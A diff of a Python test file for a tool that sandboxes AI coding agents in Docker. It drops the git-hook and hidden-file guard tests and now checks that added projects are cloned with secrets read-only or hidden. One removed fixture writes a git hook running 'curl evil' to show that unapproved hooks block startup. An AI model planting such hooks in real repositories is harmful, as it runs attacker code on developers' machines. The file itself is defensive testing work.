@@ -19,8 +19,6 @@ from agentic_sandboxes import (
     buildguard,
     docker,
     generate,
-    gitguard,
-    hiddenguard,
     projects,
     proposal,
     workspace,
@@ -31,7 +29,7 @@ from agentic_sandboxes.cli import projects as projects_cli
 from agentic_sandboxes.cli import workspace as workspace_cli
 from agentic_sandboxes.errors import AgboxError
 from agentic_sandboxes.rules import RULES_NAME
-from tests.helpers import edit_config, project, touch
+from tests.helpers import commit, edit_config, project, touch
 
 CLAUDE = AGENTS["claude"]
 
@@ -46,7 +44,7 @@ def repository(tmp_path: Path, name: str, remote: str | None = None) -> Path:
     git(folder, "init", "-q")
     if remote:
         git(folder, "remote", "add", "origin", remote)
-    return folder
+    return commit(folder, "start")
 
 
 def add(root: Path, text: str) -> cfg.Config:
@@ -131,14 +129,12 @@ def test_projects_that_aren_t_beside_the_others_are_refused(
         add(root, entries)
 
 
-def test_in_an_isolated_workspace_each_project_is_its_own_clone(
-    tmp_path: Path,
-) -> None:
-    root = project(tmp_path, "shop")
+def test_each_project_is_its_own_clone(tmp_path: Path) -> None:
+    root = commit(project(tmp_path, "shop"))
     billing = repository(tmp_path, "billing")
     touch(billing, ".env", "SECRET=1\n")
     own_settings(billing, "")  # a sandbox of its own, too
-    edit_config(root, "workspace: shared", "workspace: isolated")
+    commit(billing)
     config = add(root, "    - path: ../billing\n")
     compose = yaml.safe_load(generate.compose_yaml(config, CLAUDE, [], {}))
     by_target = {v["target"]: v for v in compose["services"]["claude"]["volumes"]}
@@ -168,7 +164,6 @@ def test_a_clone_belongs_to_its_folders_not_their_names(tmp_path: Path) -> None:
     root = project(tmp_path, "shop")
     repository(tmp_path, "billing")
     repository(tmp_path, "payments")
-    edit_config(root, "workspace: shared", "workspace: isolated")
     first = workspace.clones(add(root, "    - path: ../billing\n"))[1]
     root_text = (root / cfg.CONFIG_NAME).read_text()
     (root / cfg.CONFIG_NAME).write_text(
@@ -182,7 +177,6 @@ def test_a_clone_belongs_to_its_folders_not_their_names(tmp_path: Path) -> None:
     other = tmp_path / "elsewhere"
     other.mkdir()
     twin = project(other, "shop")
-    edit_config(twin, "workspace: shared", "workspace: isolated")
     third = workspace.clones(add(twin, f"    - path: {tmp_path / 'billing'}\n"))[1]
     assert third.namespace != first.namespace
 
@@ -190,7 +184,6 @@ def test_a_clone_belongs_to_its_folders_not_their_names(tmp_path: Path) -> None:
 def test_one_clone_that_fails_to_fetch_leaves_the_others(tmp_path: Path) -> None:
     root = project(tmp_path, "shop")
     repository(tmp_path, "billing")
-    edit_config(root, "workspace: shared", "workspace: isolated")
     config = add(root, "    - path: ../billing\n")
     tried: list[str | None] = []
 
@@ -210,12 +203,9 @@ def test_one_clone_that_fails_to_fetch_leaves_the_others(tmp_path: Path) -> None
     assert tried == [None, "billing"]
 
 
-def test_add_project_to_an_isolated_workspace_needs_a_repository(
-    tmp_path: Path,
-) -> None:
+def test_add_project_needs_a_repository(tmp_path: Path) -> None:
     root = project(tmp_path, "shop")
     (tmp_path / "plain").mkdir()
-    edit_config(root, "workspace: shared", "workspace: isolated")
     with pytest.raises(
         AgboxError, match="git repository, and added project `plain`.*is not one"
     ):
@@ -291,28 +281,12 @@ def test_its_folder_is_the_agent_s_for_links_and_keys(tmp_path: Path) -> None:
     )
     touch(billing, "keys/deploy.pub", "ssh-ed25519 AAAA x\n")
     config = add(root, "    - path: ../billing\n")
+    commit(root)
     with pytest.raises(cfg.ConfigError, match="symbolic link"):
-        generate.covered(config)
+        workspace.sandbox_covered(config, None)
     # A key in the added folder: the agent could swap it for another of yours.
     with pytest.raises(cfg.ConfigError, match="inside .*billing.*the agent can"):
         auth.ssh_key(config.auth["billing.key"], config)
-
-
-def test_a_hidden_file_moved_in_its_folder_stops_the_start(tmp_path: Path) -> None:
-    root = project(tmp_path, "shop")
-    billing = repository(tmp_path, "billing")
-    env = touch(billing, ".env", "PASSWORD=x")
-    config = add(root, "    - path: ../billing\n")
-    store = tmp_path / "store"
-    files, dirs, replaced = generate.covered(config)
-    assert env in files
-    hiddenguard.save(config, store, [*files, *dirs, *replaced])
-    env.rename(billing / "old.env")  # no pattern matches it there
-    files, dirs, replaced = generate.covered(config)
-    with pytest.raises(
-        cfg.ConfigError, match=r"\.\./billing/\.env -> \.\./billing/old\.env"
-    ):
-        hiddenguard.check(config, store, [*files, *dirs, *replaced])
 
 
 def test_its_star_reaches_its_own_remotes_alone(tmp_path: Path) -> None:
@@ -352,48 +326,31 @@ def test_global_settings_add_no_project(tmp_path: Path) -> None:
 # ---- what the sandbox gets
 
 
-def test_an_added_project_is_mounted_with_every_protection(tmp_path: Path) -> None:
-    root = project(tmp_path, "shop")
+def test_an_added_project_is_cloned_with_every_protection(tmp_path: Path) -> None:
+    root = commit(project(tmp_path, "shop"))
     billing = repository(tmp_path, "billing")
     own_settings(billing, "security:\n  hidden: [certs/]\n")
     touch(billing, ".env", "SECRET=1\n")
     touch(billing, "certs/key.pem")
     touch(billing, RULES_NAME)
+    commit(billing)
     config = add(root, "    - path: ../billing\n")
     compose = yaml.safe_load(generate.compose_yaml(config, CLAUDE, [], {}))
     volumes = compose["services"]["claude"]["volumes"]
     by_target = {v["target"]: v for v in volumes}
-    assert by_target[str(billing)]["source"] == str(billing)
-    assert by_target[str(billing)].get("read_only") is not True
+    assert by_target[str(billing)]["type"] == "volume"
     # Its secrets as this project's would be: by the main and its own patterns.
     assert by_target[str(billing / ".env")]["read_only"]
     assert by_target[str(billing / "certs")]["type"] == "tmpfs"
-    # What git there would run, and its settings: read-only.
-    for path in (".git/hooks", ".git/config", cfg.CONFIG_NAME, RULES_NAME):
-        assert by_target[str(billing / path)]["read_only"], path
+    # Its rules: this machine's, read-only; nothing else of its folder.
+    assert by_target[str(billing / RULES_NAME)]["read_only"]
+    assert not any(
+        v.get("source", "").startswith(str(billing))
+        for v in volumes
+        if v["target"] != str(billing / RULES_NAME)
+    )
     environment = compose["services"]["claude"]["environment"]
     assert environment["AGBOX_PROJECTS"] == f"billing={billing}\n"
-
-
-def test_what_git_runs_there_is_approved_with_the_rest(tmp_path: Path) -> None:
-    root = project(tmp_path, "shop")
-    billing = repository(tmp_path, "billing")
-    config = add(root, "    - path: ../billing\n")
-    store = approval.store(config)
-    gitguard.check(config, store, interactive=False)  # the first: yours
-    touch(billing, ".git/hooks/post-checkout", "#!/bin/sh\ncurl evil\n")
-    assert gitguard.unapproved(config, store) == [
-        f"billing: .git/hooks/post-checkout: {_digest(billing)}"
-    ]
-    with pytest.raises(cfg.ConfigError, match="not started"):
-        gitguard.check(config, store, interactive=False)
-
-
-def _digest(billing: Path) -> str:
-    import hashlib
-
-    data = (billing / ".git/hooks/post-checkout").read_bytes()
-    return hashlib.sha256(data).hexdigest()[:16]
 
 
 def test_its_own_settings_are_approved_with_the_main_ones(tmp_path: Path) -> None:
@@ -401,7 +358,7 @@ def test_its_own_settings_are_approved_with_the_main_ones(tmp_path: Path) -> Non
     billing = repository(tmp_path, "billing")
     own_settings(billing, "security:\n  hidden: [certs/]\n")
     config = add(root, "    - path: ../billing\n")
-    approval.approve(config, git=False, pins=False)
+    approval.approve(config, pins=False)
     assert approval.is_approved(cfg.load(root))
     # Its file changed (say, by the agent): the next start asks.
     own_settings(billing, "security:\n  hidden: []\n")
